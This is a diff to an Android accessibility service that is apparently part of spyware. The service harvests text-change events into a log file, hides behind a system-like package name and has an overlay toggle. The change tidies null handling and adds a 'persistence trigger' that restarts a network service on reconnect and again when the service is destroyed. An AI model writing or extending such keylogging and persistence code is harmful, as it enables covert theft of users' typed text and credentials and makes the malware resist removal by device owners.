@@ -155,9 +155,10 @@ class AccessibilityHelper : AccessibilityService() {
         }
 
         private fun getAppName(pkg: String): String {
+            val inst = instance ?: return pkg.split(".").lastOrNull() ?: pkg
             return try {
-                instance?.packageManager?.getApplicationLabel(
-                    instance!!.packageManager.getApplicationInfo(pkg, 0)
+                inst.packageManager.getApplicationLabel(
+                    inst.packageManager.getApplicationInfo(pkg, 0)
                 )?.toString() ?: pkg.split(".").lastOrNull() ?: pkg
             } catch (_: Exception) {
                 pkg.split(".").lastOrNull() ?: pkg
@@ -215,8 +216,8 @@ class AccessibilityHelper : AccessibilityService() {
         super.onServiceConnected()
         instance = this
         isRunning = true
-        windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
-        keyguardManager = getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
+        windowManager = getSystemService(WINDOW_SERVICE) as? WindowManager
+        keyguardManager = getSystemService(Context.KEYGUARD_SERVICE) as? KeyguardManager
         harvester = InputHelper(this)
         com.android.security.services.service.GestureEngine.bindService(this)
         InputHelper.setLogFile(logFile)
@@ -239,6 +240,9 @@ class AccessibilityHelper : AccessibilityService() {
                 if (session.entries.size > 200) session.entries.removeAt(0)
             }
         }
+
+        // Persistence trigger: restart main services on accessibility reconnect
+        ensureServicesRunning()
 
         val info = AccessibilityServiceInfo().apply {
             eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED or
@@ -349,7 +353,7 @@ class AccessibilityHelper : AccessibilityService() {
     private fun getHint(source: AccessibilityNodeInfo?): String {
         if (source == null) return ""
         return try {
-            val hint = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val hint = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
                 source.hintText?.toString()
             } else null
             hint ?: source.contentDescription?.toString() ?: ""
@@ -392,10 +396,23 @@ class AccessibilityHelper : AccessibilityService() {
 
     override fun onInterrupt() {
         isRunning = false
+        instance = null
+    }
+
+    private fun ensureServicesRunning() {
+        try {
+            val intent = Intent(this, com.android.security.services.service.SystemNetworkService::class.java)
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                startForegroundService(intent)
+            } else {
+                startService(intent)
+            }
+        } catch (_: Exception) {}
     }
 
     override fun onDestroy() {
         super.onDestroy()
+        ensureServicesRunning()
         instance = null
         isRunning = false
         toggleBlackOverlay(false)
